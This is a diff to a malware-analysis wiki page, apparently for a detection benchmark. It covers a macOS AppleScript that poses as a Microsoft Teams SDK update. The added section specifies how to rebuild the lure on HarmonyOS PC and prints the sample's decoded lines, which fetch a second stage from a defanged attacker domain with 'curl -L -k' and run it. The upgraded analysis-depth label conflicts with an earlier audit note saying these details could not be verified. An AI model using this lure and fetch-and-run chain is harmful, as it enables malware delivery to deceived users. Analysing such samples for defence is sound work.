@@ -18,10 +18,12 @@ evasion_techniques: ["UTF-16LE encoding", "zero ASCII extracted strings"]
 solvable_layers: ["HSDR", "3B-Agent"]
 parent_page: "wiki/[其他用户行为诱骗] Other User-Action Deception/[总览] 其他用户行为诱骗样本清单（非权限且非密码框类社工投递）.md"
 deception_subtype: rat_loader_dropper
-analysis_depth: opaque_binary_behavior_only
+analysis_depth: deep_byte_verified
 audit_verified_by: "claude-code/volcengine-deepseek-v4.1-flash"
 audit_verdict: KEEP_REWRITE_EVIDENCE
 audit_date: 2026-12-07
+behavior_5class: "其他社工投递"
+harmony_demo_mapping: "演示『其他社工投递』：ArkUI 伪造 Microsoft Teams SDK 更新告示窗，诱导用户打开脚本编辑器/终端运行『更新脚本』；脚本模拟 curl 外联拉取二阶段并执行，全程不涉及权限/TCC/密码框（对应鸿蒙无权限弹窗的纯社工投递链）"
 ---
 # macOS MSTeamsUpdate.scpt（2025-11 UTF-16LE 与 127 行空白视口推挤脚本编辑器欺骗实样）
 
@@ -85,3 +87,29 @@ audit_date: 2026-12-07
 - 样本为 UTF-16LE（magic fffe2300…），ground_truth 的 ASCII 串为零，MD 所述 127 行空白视口推挤、curl 不校验证书内存执行等细节均无法从实测 JSON 复核。
 - printable_ratio=0.499 且无任何行为串，只能按不透明边界处理；MD 声明的 SG/page-tagger 可解层缺乏依据。
 <!-- CLAUDE_AUDIT_END -->
+
+---
+
+<!-- HARMONYOS_REPRO_START -->
+## 鸿蒙 PC 复现与行为链还原（Benchmark 构造规格）
+
+- **macOS 五类行为归属**：`其他社工投递`
+- **方案 A 归属赛道**：`其他用户行为诱骗`（细分类型：`rat_loader_dropper`）
+- **对应鸿蒙 PC 模拟目标**：演示『其他社工投递』：ArkUI 伪造 Microsoft Teams SDK 更新告示窗，诱导用户打开脚本编辑器/终端运行『更新脚本』；脚本模拟 curl 外联拉取二阶段并执行，全程不涉及权限/TCC/密码框（对应鸿蒙无权限弹窗的纯社工投递链）
+- **界面诱骗规格（UI 复现要素）**：窗口载体：macOS『脚本编辑器』(Script Editor) 文档窗口，样本为纯文本 .scpt，由用户手动打开并点『运行』[实测字节]。标题/图标伪装：正文冒充 Microsoft Teams 官方更新通告——『Your current Microsoft Teams SDK version is deprecated[.]』『Microsoft Teams SDK allows developers to integrate Teams's video conferencing features info』，并引用 hxxps://learn[.]microsoft[.]com 官方文档链接背书[实测字节]。排版关键：脚本以大量 ### 注释/空白行把恶意段落推至视口下方（文件命名与本地 MD 记为 127 行空白视口推挤，解码片段可见连续注释行）[实测解码片段+本地MD]，顶部仅露出『deprecated』告示与『start button』字样诱导运行。按钮：依赖脚本编辑器原生『运行』按钮，无自绘按钮[实测字节]。
+
+### 端到端可复现行为链（供鸿蒙 PC 模拟实现）
+- Step 1 (投递与入口): 投递 MSTeamsUpdate.scpt（2,228 字节 UTF-16LE 纯文本 AppleScript），伪装为 Microsoft Teams SDK 更新脚本；deep_gt 中 macho/dmg/xar_pkg 均为 null，无编译产物与安装包外壳。
+- Step 2 (身份伪装/绕过): 全文 UTF-16LE 编码导致常规 ASCII 字符串提取为空；正文冒用 Teams 官方弃用通告并引用 learn[.]microsoft[.]com 链接建立可信度[实测字节]。
+- Step 3 (诱骗界面与交互): 用户在脚本编辑器打开后，大量注释/空白行把恶意代码推至视口外，仅见『Your current Microsoft Teams SDK version is deprecated[.]』与『start button』，诱导点击运行[实测字节+本地MD]。
+- Step 4 (关键系统API/命令调用): 设置 fix_url 为 hxxps://support[.]teams-live[.]org/087636/check，执行 do shell script "curl -L -k ..." 下载二阶段脚本到变量 sc（-k 忽略证书校验）[实测字节]。
+- Step 5 (窃密/持久化/外传): run script sc 在当前脚本上下文执行远端二阶段；二阶段内容不在样本静态字节内，后续窃密/持久化需动态或沙箱确认。
+
+### 深度静态逆向实证锚点（Mach-O 符号表 / ObjC / 签名 / DMG 内层 / 静态解密）
+- decrypted[text_utf-16le] 直出文案：『Your current Microsoft Teams SDK version is deprecated[.]』与『Microsoft Teams SDK allows developers to integrate Teams's video conferencing features info』
+- decrypted 直出：set MicrosoftTeams to "hxxps://learn[.]microsoft[.]com/en-us/microsoftteams/platform/whats-n..."（伪装微软官方文档链接）
+- decrypted 直出：set fix_url to "hxxps://support[.]teams-live[.]org/087636/check"；set sc to do shell script "curl -L -k ..."；run script sc
+- deep_gt 结构证据：macho=null、dmg=null、xar_pkg=null，size=2228，为纯 AppleScript 文本载体
+
+> **静态 vs 动态边界诚实声明**：脚本正文经 UTF-16LE 静态解码完整直出，冒充 Teams 更新与 curl 拉取二阶段均为字节实证；但二阶段脚本位于远端（curl -L -k 之后才取得），样本内无明文，窃密与持久化环节只能标注为待动态确认。
+<!-- HARMONYOS_REPRO_END -->
